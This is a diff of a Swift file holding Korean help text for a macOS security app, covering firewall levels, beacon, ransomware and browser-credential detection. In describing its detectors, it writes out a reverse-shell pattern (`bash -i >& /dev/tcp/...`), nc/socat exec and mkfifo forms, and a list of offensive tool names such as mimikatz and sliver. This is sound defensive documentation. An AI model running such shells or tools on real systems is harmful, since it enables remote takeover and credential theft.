@@ -1,5 +1,5 @@
 // ─────────────────────────────────────────────────────────────────────────────
-// Mirrored from the RoamSwitch app source tree — RoamSwitch 2.3.3 (build 234).
+// Mirrored from the RoamSwitch app source tree — RoamSwitch 2.4.0 (build 236).
 // The RoamSwitch app is the source of truth. Do NOT edit this copy: changes here
 // are not compiled into the shipping app and are overwritten on the next sync.
 // Regenerate with ./scripts/sync-from-roamswitch.sh — see SYNC.md.
@@ -54,8 +54,8 @@ extension RoamSwitchKnowledgeBase {
                 summary: "현재 네트워크의 게이트웨이 MAC 주소를 등록된 네트워크와 비교하여 해당 네트워크의 보호 수준을 자동으로 적용합니다. 등록되지 않은 네트워크에는 외부 기본 보호 수준(초기값은 최대 잠금)이 적용됩니다. 무료 버전에서도 사용할 수 있습니다.",
                 details: """
                 • 🟢 신뢰함 (개방 - 보호 해제): 예를 들어 집. 방화벽 해제, 공유 서비스(SSH / SMB / 화면 공유)와 AirDrop 허용.
-                • 🟡 표준 보호 (방화벽과 스텔스): 예를 들어 회사나 테더링. PF 패킷 필터와 스텔스 모드로 외부 탐색을 차단하면서 공유 서비스는 유지.
-                • 🔴 최대 잠금 (공유·AirDrop 정지): 카페, 공용 Wi-Fi, 등록되지 않은 네트워크. 모든 수신 차단, 파일 공유와 화면 공유 정지, AirDrop 비활성화. 원격 로그인(SSH)은 멈추지 않으며, 방화벽이 다른 기기에서 오는 연결을 차단합니다.
+                • 🟡 표준 보호 (방화벽과 스텔스): 예를 들어 회사나 테더링. macOS 방화벽이 들어오는 연결을 모두 차단하고, 스텔스 모드를 켭니다. 외부에서 오는 ping(ICMP 에코 요청)에는 응답하지 않습니다(Tailscale 터널을 통한 것은 제외). 최대 잠금과 달리 파일 공유, 화면 공유, 원격 로그인(SSH)은 멈추지 않지만, 다른 기기에서는 사용할 수 없습니다. 외부 연결을 받거나 ping에 응답해야 하는 네트워크는 🟢 신뢰로 설정하세요.
+                • 🔴 최대 잠금 (공유 차단·AirDrop 정지): 카페, 공용 Wi-Fi, 등록되지 않은 네트워크. 모든 수신 차단, 파일 공유와 화면 공유로 들어오는 연결 거부(서비스는 계속 실행), AirDrop 비활성화. 외부에서 오는 ping(ICMP 에코 요청)에는 응답하지 않습니다(Tailscale 터널을 통한 것은 제외). 원격 로그인(SSH)은 멈추지 않으며, 방화벽이 다른 기기에서 오는 연결을 차단합니다.
                 • 판단 방식: 네트워크가 변경되면 게이트웨이의 MAC 주소를 읽어 등록된 네트워크와 비교합니다. 게이트웨이가 바뀌지 않는 경로 이벤트(DHCP 갱신, Wi-Fi 로밍)는 전체 재판정을 일으키지 않습니다.
                 • 내부 구조: 특권 헬퍼 `RoamSwitchHelper`(XPC 경유)가 전용 `pfctl` 앵커를 관리하여 커널 수준에서 패킷을 폐기합니다.
                 • 수동 오버라이드: 수동 오버라이드에서 각 등급별로 다음 네트워크 연결 해제 시까지(권장), 1시간 동안, 4시간 동안, 해제할 때까지 유지 중에서 선택할 수 있습니다(set_manual_override 참조).
@@ -215,6 +215,22 @@ extension RoamSwitchKnowledgeBase {
                 """,
                 recommendation: "외출 중 Bluetooth 액세서리를 사용하지 않는다면 켜서 전파 탐색과 원치 않는 페어링을 방지하세요."
             ),
+            LocalizedEntry(
+                id: "feat_beacon_periodicity_watch",
+                title: "주기적인 통신 감지 (Pro, 기본값은 꺼짐)",
+                summary: "이 Mac의 프로그램이 같은 대상에 거의 일정한 간격으로 새 연결을 계속 맺을 때 알립니다. 업데이트 확인이나 동기화 프로그램도 그렇게 하고, 일정한 주기로 자기 서버를 부르는 악성코드도 그렇게 하므로, 알림은 연결이 주기적이라는 사실만 알리고 아무것도 차단하지 않습니다. Pro 전용이며 기본값은 꺼짐입니다.",
+                details: """
+                • 여는 방법: 메뉴의 「주기적인 통신 감지 (Pro)」. Pro에서도 기본값은 꺼짐입니다. RoamSwitch의 네트워크 확장(링크 보호와 같은 것) 위에서 동작하므로, 확장이 승인되지 않으면 아무것도 하지 않습니다(`get_guard_status`에는 꺼짐으로, `system_extension_not_approved` 또는 `system_extension_not_active`와 함께 나옵니다).
+                • 주기적이라고 보는 조건: 한 프로그램에서 한 대상으로 가는 새 외부 TCP 연결이며, 간격이 12번 이상이고, 평균 간격이 20초에서 15분 사이이며, 편차(변동 계수)가 0.2 이하일 때입니다. 연결이 주기적이라는 것만 알리고 원인은 정하지 않습니다. 업데이트 확인, 동기화, 상태 점검도 주기적이기 때문입니다. UDP(QUIC)는 세지 않습니다. 연결 하나를 계속 열어 두는 프로그램은 새 연결을 만들지 않으므로 보이지 않고, 간격이 불규칙한 것도 대상이 아닙니다.
+                • 알림 내용: 프로그램과 대상, 평균 간격(초)과 연속 연결 횟수를 알리고, 프로그램의 경로, 서명(팀 ID 또는 서명 없음), 편차, 기간(분), 실행한 프로그램을 보여 줍니다. 같은 계열은 하루에 한 번까지만 알립니다. 한꺼번에 많이 발견되면 5건은 하나씩 알리고 나머지는 한 건으로 묶어 알립니다. 알림만 하며 아무것도 차단하지 않습니다.
+                • 처음부터 알리지 않는 것: 잘 알려진 30개 개발사(브라우저, 동기화, 메일·메신저, 업데이터, 개발 도구. 예: Google, Microsoft, Mozilla, Dropbox, Slack, Zoom, Tailscale, Docker, GitHub, Anthropic)의 유효한 서명을 가진 프로그램, 시스템 폴더에 있는 macOS 자체 프로그램, RoamSwitch 자체 프로그램입니다. Apple의 ssh, scp, sftp가 사설 주소의 22번 포트에 일정한 간격으로 연결하는 것은 알리지 않고 알림 기록에만 남깁니다. RoamSwitch의 이벤트 전송 대상으로 가는 통신은 도착하지 않는 전송을 놓치지 않도록 항상 알리며 중지할 수 없습니다.
+                • 알림 중지: 알림의 버튼을 쓰거나, 메뉴의 「중지한 주기적인 통신 알림…」에 직접 입력합니다. 중지할 수 있는 것은 세 가지입니다. 서명의 팀 ID(그 개발사의 모든 프로그램, 서명이 유효한 것만), 프로그램 경로(그 경로만), 통신 대상(호스트 이름 또는 IP 주소, 포트는 생략 가능, 정확히 일치하는 것만). 알림에는 회사의 알림을 중지하는 버튼, 프로그램의 알림을 중지하는 버튼, 「이 통신 대상만 중지」 버튼이 있습니다.
+                • 통신 대상으로 중지: 「이 통신 대상만 중지」는 알림에 나온 프로그램과 그 통신 대상의 조합을 중지합니다. 그 프로그램이 그 대상으로 연결할 때만 해당됩니다. 가상 머신을 실행하는 앱처럼 한 프로그램이 많은 대상에 연결하는 경우에도 프로그램 전체를 중지하지 않아도 됩니다. 셸, 인터프리터, python이나 curl 같은 네트워크 도구, 정체를 알 수 없는 프로그램처럼 팀 ID나 경로로 지정할 수 없는 경우에는, 이 버튼이 그 대상을 모든 프로그램에 대해 중지합니다.
+                • 중지한 알림 목록은 개발자 이름을 「개발자 이름 (팀 ID …)」로 표시합니다. 이름을 찾지 못한 것은 「개발자 이름을 알 수 없음 (팀 ID …)」입니다. 이름은 항목을 추가할 때 서명에서 읽어 표시에만 쓰고, 일치 판단에는 쓰지 않습니다. 기한은 없고 다시 켜기 전까지 중지된 채로 있습니다. 목록은 64건까지이며, 알림의 버튼으로 중지할 수 있는 것은 하루 20건까지입니다. 창의 「중지한 알림 모두 다시 켜기」로 목록을 비울 수 있습니다. 중지한 알림은 보내지 않고 알림 기록에도 남기지 않습니다.
+                • MCP: `get_guard_status`의 `beaconPeriodicityWatch` 항목에 `userExclusionCount`와 `userExclusions`(kind, value, 짝이 되는 프로그램, developerName, addedAt)가 있습니다. 읽기 전용이며, MCP로 중지하거나 다시 켤 수는 없습니다.
+                """,
+                recommendation: "알림이 나오면 프로그램의 입수 경로와 대상을 확인하세요. 아는 프로그램이면 알림의 버튼으로 그 알림을 중지합니다. 모르는 프로그램이면 프로그램의 경로, 서명, 실행한 프로그램을 살펴보세요."
+            ),
         ]
     }
 
@@ -344,28 +360,31 @@ extension RoamSwitchKnowledgeBase {
                 summary: "브라우저에서 의심스러운 URL을 열기 전에 기기 내에서만 분석하여 유니코드 동형 문자, 서브도메인 위장, 고위험 TLD, 평문 HTTP, 원시 IP 주소 등을 기준으로 100점 만점으로 위험도를 평가합니다. 무료 버전에서도 사용할 수 있습니다.",
                 details: """
                 • 열기: 악성코드 보호 → "🔗 링크 수동 확인…" 또는 MCP 도구 `audit_url_safety`.
+                • MCP에서: 도구 `audit_url_safety`도 같은 분석을 하며, 기본적으로 이 Mac 안에서만 합니다. 이 창에서 “AI 도구(MCP audit_url_safety)도 리디렉션 대상과 이메일 DNS를 확인하게 하기”를 켜면(기본값 꺼짐) AI가 넘긴 링크에도 리디렉션 추적, 인증서 발급일 확인, 이메일 DNS 조회를 합니다. 내부 주소에는 연결하지 않으며 분당 10회까지입니다.
                 • 무력화 표기 주소: 위협 보고서에 쓰인 `hxxps://example[.]com` 같은 표기 그대로 붙여 넣을 수 있습니다. 분석 전에 원래 주소로 되돌립니다.
                 • 동형 문자: 키릴 문자나 그리스 문자처럼 비슷하게 생긴 글자(Punycode / `xn--`)를 탐지합니다.
                 • 서브도메인 위장: `apple.com.login-verify.xyz`처럼 유명 브랜드 이름을 끼워 넣은 구조를 분석합니다.
                 • 고위험 TLD: 일회성 피싱에서 흔히 쓰이는 `.xyz`, `.top`, `.tk`, `.icu` 등에 감점을 매깁니다.
                 • 평문 HTTP와 원시 IP: 로그인 페이지에서 암호화되지 않은 HTTP와 순수 IP 주소 URL을 경고합니다.
                 • 위협 피드: 호스트(또는 상위 도메인)가 링크 보호가 쓰는 위협 피드에 올라 있으면 위험으로 판정하고, 링크 보호가 차단할 링크로 취급합니다. 확인은 이 Mac에 이미 있는 피드 파일을 읽기만 하며 통신하지 않습니다.
-                • 완전히 로컬에서 처리: URL이 외부 분석 API로 전송되지 않으므로 기밀 URL이나 토큰이 유출되지 않습니다. 단축 URL을 펼칠 때(리디렉션 추적)에만 해당 URL 자체에 직접 접속합니다. 리디렉션 대상이 이 Mac이나 사내 네트워크의 주소(루프백, 사설, 클라우드 메타데이터)이면 연결하지 않고 거기서 멈추며, 화면에 이유를 표시합니다.
+                • 통신 범위: URL이 외부 분석 API로 전송되지 않으므로 기밀 URL이나 토큰이 개발사나 제3자 분석 서비스로 넘어가지 않습니다. 링크를 수동으로 점검할 때만 입력한 URL과 그 리디렉션 대상에 HEAD 요청을 보내 연결될 곳을 확인합니다(페이지 본문은 가져오지 않고, 쿠키와 Referer는 보내지 않습니다). 리디렉션 대상이 이 Mac이나 사내 네트워크의 주소(루프백, 사설, 클라우드 메타데이터)이면 연결하지 않고 거기서 멈추며, 화면에 이유를 표시합니다. 이메일 주소를 진단할 때는 해당 도메인의 MX, SPF, DMARC DNS 레코드도 조회합니다.
                 """,
                 recommendation: "이메일이나 채팅으로 받은 의심스러운 링크는 바로 클릭하지 말고 먼저 링크 안전성 진단으로 확인하세요."
             ),
             LocalizedEntry(
                 id: "feat_ransomware_canary_guard",
                 title: "랜섬웨어 미끼 파일 탐지 & 프로세스 정지를 동반한 자율 에어갭 (Pro)",
-                summary: "사용자 폴더에 숨겨진 미끼(canary) 파일을 배치합니다. 그중 하나라도 수정, 삭제, 이름 변경되는 순간 자동으로 네트워크를 차단하고 공유 서비스를 정지하며 의심되는 프로세스를 일시 정지(SIGSTOP)합니다.",
+                summary: "사용자 폴더에 숨겨진 미끼(canary) 파일을 배치합니다. 그중 하나라도 수정, 삭제, 이름 변경되는 순간 자동으로 네트워크를 차단하고 들어오는 공유 연결을 거부하며 의심되는 프로세스를 일시 정지(SIGSTOP)합니다.",
                 details: """
                 • 미끼 파일: `~/Library/Application Support/RoamSwitch/CanaryGuard/`에 4개, 그리고 문서, 데스크탑, 다운로드, 사진 폴더에 `.roamswitch_security_canary_do_not_delete`로 시작하는 숨김 파일이 있습니다. 각 파일의 SHA-256이 기준값으로 기록됩니다.
                 • 탐지 방식: 실시간 kqueue 감시와 60초마다의 확인을 함께 사용합니다. 파일별로 10초의 대기 시간을 두어 한 번의 이벤트 폭주가 중복 처리되지 않도록 합니다. 지난 60초 이내에 수정된 실제 파일은 영향을 받았을 가능성이 있는 파일로 기록됩니다.
-                • 자동 대응: (1) 응용 프로그램 방화벽 잠금 (2) 에어갭 봉쇄(pf가 모든 트래픽을 차단하고 Wi-Fi 무선을 끔, feat_airgap_containment) (3) 공유 서비스(SMB / 화면 공유) 정지 (4) 의심되는 프로세스를 강제 종료 대신 SIGSTOP으로 일시 정지 (5) 긴급 경보와 최전면 긴급 창 표시. 격리 중에도 원격 로그인(SSH)은 멈추지 않으며, pf의 전체 차단이 다른 기기에서 오는 연결을 버립니다.
+                • 자동 대응: (1) 응용 프로그램 방화벽 잠금 (2) 에어갭 봉쇄(pf가 모든 트래픽을 차단하고 Wi-Fi 무선을 끔, feat_airgap_containment) (3) 파일 공유(SMB)와 화면 공유로 들어오는 연결 거부 (4) 의심되는 프로세스를 강제 종료 대신 SIGSTOP으로 일시 정지 (5) 긴급 경보와 최전면 긴급 창 표시. 격리 중에도 원격 로그인(SSH)은 멈추지 않으며, pf의 전체 차단이 다른 기기에서 오는 연결을 버립니다.
                 • 종료 대신 정지하는 이유: 네트워크가 이미 차단되었으므로 정지된 프로세스는 더 이상 피해를 줄 수 없습니다. 오탐이었다면 해제 시 SIGCONT로 재개되어 데이터 손실이 없습니다.
                 • 파일 되찾기: 긴급 창에 무료 복호화 도구를 모아 둔 No More Ransom과 일본 경찰청 페이지로의 링크, 그리고 앞쪽의 QR 코드가 표시됩니다(격리 중에는 이 Mac에서 열 수 없기 때문). 도구가 있는 것은 동작 방식이 분석된 일부 종류뿐이며, RoamSwitch 자체는 파일을 복호화하지 않습니다.
                 • 해제 시: 네트워크와 Wi-Fi가 복원되고, 정지된 프로세스가 재개되며, 변조된 미끼 파일이 다시 생성됩니다.
                 • 범용 탐지(엔트로피 분석, Pro): 미끼 파일을 건드리지 않는 암호화도 `Documents`·`Desktop`·`Downloads`·`Pictures`에 기록되는 파일의 내용으로 탐지합니다. 파일 전체의 섀넌 엔트로피가 7.92 이상인 파일이 5초 안에 20개 이상이 되면 대량 암호화 버스트로 취급합니다. 파일의 앞부분만, 또는 4KiB 이상의 블록을 하나 걸러 암호화하는 방식에 대비해 4KiB 단위 구간도 확인하며, 7.9 이상인 구간이 2개 이상 있는 16KiB 이상의 파일도 셉니다. ZIP·PDF·JPEG 등 압축 형식의 헤더가 온전한 파일은 대상에서 제외합니다. 구간 판정은 빌드 산출물(`.o`·`.a`·`.rlib`·`.rmeta`·`.so`·`.dylib`·`.class`·`.pyc`·`.wasm` 등)과 `target` 폴더 안에는 사용하지 않습니다. 더 작은 블록에도 대비해 파일 앞 256KiB를 256바이트 단위 구간으로 나누어, 무작위처럼 보이는 구간(7.0 이상)이 전체 구간의 5~30%를 차지하고 4구간 이상의 같은 간격(예: 2KiB마다 256바이트)으로 8곳 이상 늘어선 16KiB 이상의 파일도 셉니다. PDF나 데이터베이스 안의 압축 데이터처럼 무작위로 보이는 구간이 하나의 덩어리로 이어지기만 하는 파일은 세지 않습니다. 16바이트처럼 더 작은 블록만 암호화하는 방식은 두 판정 모두로 보이지 않습니다. 두 구간 판정만 끄고 전체 판정을 유지하려면 `defaults write com.tetsuharu.RoamSwitch RoamSwitch.RansomwareEntropyWindowRule -bool false` 를 실행합니다. 실측에서는 해당 폴더의 실제 파일 3,531개에서 추가 탐지가 없었습니다. 실제 파일 150개로 앞부분만, 그리고 4KiB 이상 블록을 하나 걸러 암호화한 경우를 모의했을 때, 파일 전체 값으로는 0~35%, 구간 판정으로는 100%를 탐지했습니다. 256바이트 판정은 Mac 한 대의 일반 파일 1,026,286개(앱, 라이브러리, 캐시, Homebrew, 개발용 폴더)에서 탐지가 0건이었고, 실제 파일 150개에서 2KiB마다 256바이트를 무작위 바이트로 바꾼 모의에서는 150개 모두를 탐지했습니다.
+                • 범용 탐지의 동작: 랜섬웨어 규칙(엔트로피 분석 탐지 등)은 파일에 쓴 프로세스나 그 부모가 패키지에 속하지 않은 새 코드(하루 안에 임시 폴더, 다운로드, 공유 폴더, 외부 볼륨, 캐시에 놓인 것)를 실행할 때만 프로세스를 일시 정지합니다. 이때 그 코드를 실행하는 프로세스와 그것이 시작한 프로세스, 위의 대화형 셸을 일시 정지하며, 일시 정지는 사람이 재개하거나 종료할 때까지 계속됩니다. 그 밖에는 프로세스를 멈추지 않고 네트워크를 차단(Air-Gap)하고 알림을 보냅니다. 일부 패턴은 기록만 남기고 네트워크도 차단하지 않습니다. 미끼 파일 탐지는 파일에 쓴 프로세스를 특정했을 때 일시 정지합니다.
+                • 전체 디스크 접근 권한이 없을 때: RoamSwitch가 기록된 내용을 읽을 수 없으면, 파일 덮어쓰기가 급증해도 암호화인지 확인할 수 없습니다. 이 경우에는 급증을 기록하고(`get_incident_timeline`의 `record_only_content_unread`) 알림은 하루에 한 번 보냅니다. 쓰는 쪽의 형태가 어떻든 Air-Gap도, 프로세스 일시 정지도 하지 않습니다. 내용을 확인하게 하려면 시스템 설정의 「개인정보 보호 및 보안」→「전체 디스크 접근 권한」에서 RoamSwitch를 켜세요.
                 • 기본값: Pro를 처음 활성화할 때 자동으로 켜집니다. 사고 기록은 MCP 도구 `get_canary_status`로 확인할 수 있습니다. 메뉴의 "랜섬웨어 방어 시뮬레이션(동작 확인)"으로 안전하게 테스트할 수 있습니다.
                 • 배치된 수: 메뉴 항목에 '배치 N/M'이 표시됩니다. 하나도 배치하지 못하면 ⚠️와 이유가 표시됩니다. 자격 증명 허니토큰도 같아서, 배치하지 못한 이유(이미 실제 파일이 있음, 심볼릭 링크가 있음, 쓰기 실패)를 세어 `get_honeytoken_status`의 placement에 표시합니다.
                 """,
@@ -380,6 +399,7 @@ extension RoamSwitchKnowledgeBase {
                 • 감지 시 스냅샷: 미끼 파일이 감지될 때도 만들지만, 암호화된 파일을 포함할 수 있어 복구 원본으로는 권장하지 않습니다.
                 • 보존 모드: 감지 시 스냅샷이 가장 최근인 동안(최대 7일)에는 새 사전 스냅샷 생성과 오래된 스냅샷 정리를 멈춰, 암호화 이전의 마지막 세대가 밀려나지 않게 합니다.
                 • 꺼내기: 메뉴의 "랜섬웨어 복구…"에서 권장 스냅샷(남아 있는 가장 최근 사전 스냅샷)의 파일이나 폴더를 `~/RoamSwitch-Recovered/<스냅샷 ID>/`로 복사합니다. 기존 파일은 덮어쓰지 않으며, 전체 되돌리기는 제공하지 않습니다. 복구는 항상 수동입니다.
+                • 쓰기 직전의 사본(보관소): 보관소가 켜져 있으면, 보호하는 폴더(문서, 데스크탑, 사진, 다운로드)의 파일이 다시 쓰이거나 삭제되기 직전에 원래 내용을 보관소에 복사합니다. 공격 중에 여유 공간이 줄어들면 macOS가 로컬 스냅샷을 삭제할 수 있습니다(VM에서 측정: 여유 공간보다 큰 다시 쓰기를 시작하고 약 41초 후). 따라서 파일을 되돌릴 때는 먼저 "랜섬웨어 복구…" 창 위쪽의 사본에서 `~/RoamSwitch-Recovered/vault/`로 꺼내고, 사본이 다루지 않는 파일은 스냅샷에서 꺼냅니다. 스냅샷은 보조 수단입니다.
                 • 제약: macOS는 로컬 스냅샷을 약 24시간 뒤에 자동으로 삭제할 수 있으며(여유 공간이 적으면 더 빨리), 남아 있지 않은 세대는 사용할 수 없습니다. 파일을 꺼내려면 전체 디스크 접근 권한에서 RoamSwitch를 허용해야 합니다(스냅샷 생성에는 불필요).
                 • MCP: 읽기 전용 `get_ransomware_recovery_snapshots`로 목록과 권장 항목을 확인할 수 있습니다(복원은 할 수 없습니다).
                 • Pro: 이 화면(목록 및 파일 꺼내기)과 MCP 도구는 Pro 기능입니다. 스냅샷 촬영 자체는 Pro가 아니어도 동작합니다.
@@ -438,7 +458,7 @@ extension RoamSwitchKnowledgeBase {
                 • 알림: 알림(Pro)과 인시던트 타임라인 기록(출처 execRecorder, 조치 「알림 전용」). 알림 하나만으로 Air-Gap 등의 격리가 발동되는 일은 없습니다.
                 • 저장: /Library/Application Support/RoamSwitch/exec_log 아래의 세그먼트 분할 JSON Lines(root 전용 0700/0600. 명령줄에 비밀 정보가 포함될 수 있어, 앱·뷰어·MCP 서버는 권한 있는 헬퍼를 통해서만 읽습니다), 기본 200MB·14일(변경 가능. 디스크 여유 공간이 5%와 1GB를 넘는 동안 최근 72시간분은 크기의 4배까지 보관합니다), 충돌에도 안전한 로테이션. 세그먼트를 해시 체인으로 연결해 삭제·수정·잘림을 탐지합니다(「체인 검증」). 변조 탐지일 뿐 변조 방지는 아닙니다. 환경 변수는 기록하지 않지만 명령줄 인수에는 민감한 정보가 포함될 수 있습니다.
                 • 부하 대책: 과부하 시 오래된 줄부터 버리는 제한 큐(건수 표시), 지수 백오프 재시작, 끄면 eslogger가 완전히 중지됩니다.
-                • exec.offensive_tool_inventory와 exec.offensive_tool_burst의 공격 도구 이름에 chisel, ligolo, ligolo-ng, suo5, stowaway, iox, venom, mimikatz, certipy, rubeus, kerbrute, bloodhound, sharphound, sliver, havoc, godzilla, behinder, antsword, weevely, fscan, gogo, ehole, oneforall, ksubdomain, dnsx, subzy, tlsx, cdncheck와 impacket 계열 도구를 추가했습니다. frp, nps, ngrok, ssh는 일상적으로 쓰이므로 넣지 않았습니다. exec.offensive_tool_burst은 이제 실행 파일이 /Users, /tmp, /private/tmp, /var/folders 등에 있는 프로그램(Go나 Rust로 만들어 도구를 직접 실행하는 에이전트)도 대상으로 합니다. 터미널, ssh, login 아래의 연쇄는 이전처럼 제외됩니다.
+                • exec.offensive_tool_inventory와 exec.offensive_tool_burst의 공격 도구 이름에 chisel, ligolo, ligolo-ng, suo5, stowaway, iox, venom, mimikatz, certipy, rubeus, kerbrute, bloodhound, sharphound, sliver, havoc, godzilla, behinder, antsword, weevely, fscan, gogo, ehole, oneforall, ksubdomain, dnsx, subzy, tlsx, cdncheck와 impacket 계열 도구를 추가했습니다. frp, nps, ngrok, ssh는 일상적으로 쓰이므로 넣지 않았습니다. exec.offensive_tool_burst은 이제 실행 파일이 /Users, /tmp, /private/tmp, /var/folders 등에 있는 프로그램(Go나 Rust로 만들어 도구를 직접 실행하는 에이전트)도 대상으로 합니다. 터미널, ssh, login에서 시작된 프로그램은 이전처럼 제외됩니다.
                 • 보기와 내보내기: 메뉴 → 악성코드 방어 → 「프로세스 실행 기록…」(검색, 프로세스 트리, JSON Lines 내보내기). MCP 도구 `search_exec_events`, `get_process_tree`(Pro, 읽기 전용). 출력 안전: 프로세스 경로·인수·서명 ID는 공격자가 임의로 만들 수 있으므로, 제어 문자를 제거하고 문자열당 300자로 제한하며 알려진 비밀 정보 형식과 비밀 이름 플래그의 값을 ****로 가리고, JSON 뒤에 신뢰할 수 없는 외부 데이터임을 알리는 두 번째 텍스트 블록을 덧붙입니다. 검색어(`query`)도 이미 마스킹된 명령줄에 대해서만 대조되며(마스킹된 값은 검색으로 찾을 수 없습니다), 3자 이상이어야 하고, 검색어가 있는 검색은 세션마다 횟수가 제한되므로 검색으로 비밀 정보를 한 글자씩 알아낼 수 없습니다. 앱 자체의 보기 화면은 본인의 로그를 전체 텍스트로 검색합니다.
                 """,
                 recommendation: "인시던트 조사용 실행 이력이 필요할 때 켜세요. 먼저 전체 디스크 접근 권한에서 RoamSwitch를 허용합니다. 알림은 침해의 증거가 아니라 로그에서 확인할 단서로 다뤄 주세요."
@@ -492,7 +512,7 @@ extension RoamSwitchKnowledgeBase {
                 summary: "몇 초마다 로그인한 사용자의 셸이나 인터프리터의 입력과 출력이 외부 서버로의 TCP 연결로 되어 있지 않은지 확인하고, 리버스 셸이 의심되면 알립니다. Pro 전용이며 기본으로 켜져 있습니다.",
                 details: """
                 • 여는 방법: 메뉴 막대의 '🐚/✅ 리버스 셸 상시 감시 (Pro)'로 전환합니다.
-                • 방식: 4초마다 libproc으로 프로세스 목록과 각 프로세스가 연 파일 디스크립터를 읽습니다. lsof 같은 외부 명령은 실행하지 않으며 연결의 내용은 읽지 않습니다.
+                • 방식: 4초마다 libproc으로 프로세스 목록과 각 프로세스가 연 파일 디스크립터를 읽습니다. lsof 같은 외부 명령은 실행하지 않으며 연결의 내용은 읽지 않습니다. RoamSwitch 네트워크 확장이 설치되어 있으면, 확장이 외부로 나가는 TCP 연결을 본 즉시 그 연결을 가진 프로세스만 바로 조사합니다. 4초마다의 조사는 확장이 없어도 그대로 동작합니다.
                 • 탐지하는 형태: (1) 셸이나 인터프리터(sh, bash, zsh, python, perl, ruby, php, node 등)의 입력(0번)과 출력(1번)이 같은 '수립된 외부 TCP 연결'인 형태(`bash -i >& /dev/tcp/H/P 0>&1`, 또는 소켓을 dup2하는 Python 한 줄). (2) nc, ncat, socat이 `-e`, `--exec`, `exec:`로 다른 프로그램을 연결에 이어 주는 형태. (3) nc 옆에, 같은 부모가 시작한 입력과 출력이 파이프인 셸이 있는 형태(`mkfifo`를 쓰는 고리. Mac 기본 nc에는 `-e`가 없어서 이 형태가 쓰입니다).
                 • 보는 상대: 기본은 공인 주소만입니다. 가정 내 LAN, Tailscale(100.64.0.0/10), 컨테이너는 보지 않습니다. 원격 개발이나 ProxyCommand에서의 오탐을 피하기 위해서입니다. 메뉴의 "리버스 셸 탐지: 로컬 네트워크 안의 연결 대상도 포함"(또는 `defaults write com.tetsuharu.RoamSwitch RoamSwitch.ReverseShellWatch.IncludePrivateV1 -bool true`)을 켜면 이들도 봅니다. 루프백은 항상 보지 않습니다.
                 • 외부로 향한 연결의 판정: 대기 포트에서 받은 연결이나 로컬 포트가 49152 미만인 연결은 리버스 셸로 보지 않습니다.
@@ -523,6 +543,21 @@ extension RoamSwitchKnowledgeBase {
                 • Pro 라이선스를 잃으면 자동으로 꺼집니다.
                 """,
                 recommendation: "알림이 오면 네트워크 이름과 표시된 DNS 서버나 라우터를 확인하세요. 라우터나 통신사를 바꿨다면 수락하고, 짚이는 점이 없다면 그 네트워크 사용을 중단하세요."
+            ),
+            LocalizedEntry(
+                id: "feat_browser_credential_watch",
+                title: "브라우저 자격 증명 접근 모니터링 (Pro, 기본값은 꺼짐)",
+                summary: "브라우저가 아닌 프로그램이 브라우저의 저장된 비밀번호나 쿠키 파일을 읽을 때 알립니다. Pro 전용이며 기본값은 꺼짐, 알림만 합니다. 백업 프로그램처럼 아는 프로그램은 예외로 둘 수 있습니다.",
+                details: """
+                • 여는 방법: 메뉴의 「브라우저 자격 증명 접근 모니터링 (Pro)」. Pro에서도 기본값은 꺼짐입니다. 파일을 연 프로그램은 Endpoint Security 확장으로 알아냅니다. 확장이 없으면 파일 변화를 직접 지켜보고 나중에 lsof로 프로그램을 찾으므로, 프로그램을 특정하지 못할 수 있습니다.
+                • 보는 것: Chrome, Brave, Edge, Vivaldi, Chromium, Arc, Opera, Opera GX의 저장된 비밀번호·쿠키 파일(Login Data, Cookies), Firefox의 logins.json, key4.db, cookies.sqlite, 그리고 macOS가 RoamSwitch에 그 폴더를 읽게 허용한 경우의 Safari Cookies.binarycookies입니다. 브라우저 자신의 읽기는 알리지 않습니다.
+                • 알림 내용: 저장소, 프로그램(전체 경로와 PID), 그 부모, 명령을 보여 줍니다. 모르는 프로그램의 읽기는 자격 증명을 훔치는 악성코드일 수 있습니다(MITRE T1539). 알림만 하며 네트워크는 차단하지 않습니다.
+                • 예외(Pro): rsync, restic, Carbon Copy Cloner 같은 백업 프로그램은 이 파일들을 읽는 것이 정상입니다. 알림의 버튼을 쓰거나, 메뉴의 「중지한 브라우저 인증 정보 알림…」에 직접 입력해 예외로 둡니다. 서명의 팀 ID(그 개발사의 모든 프로그램, 서명이 유효한 것만)나 프로그램 경로(그 경로만, 경로에는 서명이 없으므로 나중에 같은 경로에 놓인 다른 파일도 해당됩니다)를 넣습니다. 기한은 없습니다. 목록은 64건까지이며, 알림의 버튼으로 중지할 수 있는 것은 하루 20건까지입니다. 창의 「중지한 알림 모두 다시 켜기」로 목록을 비울 수 있습니다.
+                • 범용 도구에는 버튼이 없습니다: sh, python, curl 같은 셸, 인터프리터, 네트워크 도구의 알림에는 버튼을 표시하지 않습니다. 예외로 두면 그것을 통해 실행되는 모든 스크립트가 가려지기 때문입니다. 그런 예외는 창에서 직접 입력할 때만 추가할 수 있습니다.
+                • 예외로 둔 접근의 처리: 배너도 알림 기록 항목도 만들지 않습니다. 보안 활동 기록에 정보로 「사용자가 예외로 둔 것」이라고 남습니다(`get_incident_timeline`의 source가 browserCredentialWatch). `get_browser_credential_watch_status`의 `recentEvents`에는 나오지 않습니다. 감시는 켜진 채로 있으며 동작 중으로 셉니다.
+                • MCP: `get_guard_status`의 `browserCredentialWatchGuard` 항목에 `userExclusionCount`와 `userExclusions`(kind, value, developerName, addedAt)가 있습니다. 읽기 전용이며, MCP로 예외를 추가할 수는 없습니다.
+                """,
+                recommendation: "직접 설치한 프로그램이 아니라면 알림을 진짜로 보세요. 프로그램의 입수 경로를 확인하고, 종료한 뒤, 그 브라우저에 저장된 비밀번호를 바꾸세요. 예외로 두는 것은 백업 도구처럼 직접 의도해서 설치한 프로그램만으로 하세요."
             ),
         ]
     }
@@ -587,7 +622,7 @@ extension RoamSwitchKnowledgeBase {
                 • 기록 파일을 읽을 수 없을 때(손상되었거나 권한이 없음)는 빈 목록이 아니라 읽을 수 없었다고 표시합니다(활동 로그 창, `get_incident_timeline`의 recordFile이 unreadable). 손상된 파일은 다음 기록 전에 .bak으로 따로 보관합니다(덮어쓰거나 삭제하지 않습니다).
                 • 기록의 연쇄: 각 기록에 바로 앞 기록의 해시(prevHash, SHA-256)를 담습니다. 기록 일부가 고쳐지거나 지워져 연쇄가 맞지 않으면 활동 로그 창에 띠를 표시하고, `get_incident_timeline`의 chain과 chainBreak로 알려 줍니다. 경고일 뿐이며, 읽을 수 있는 기록은 모두 표시합니다. 키가 없으므로 파일 전체를 다시 쓴 경우는 구별하지 못합니다.
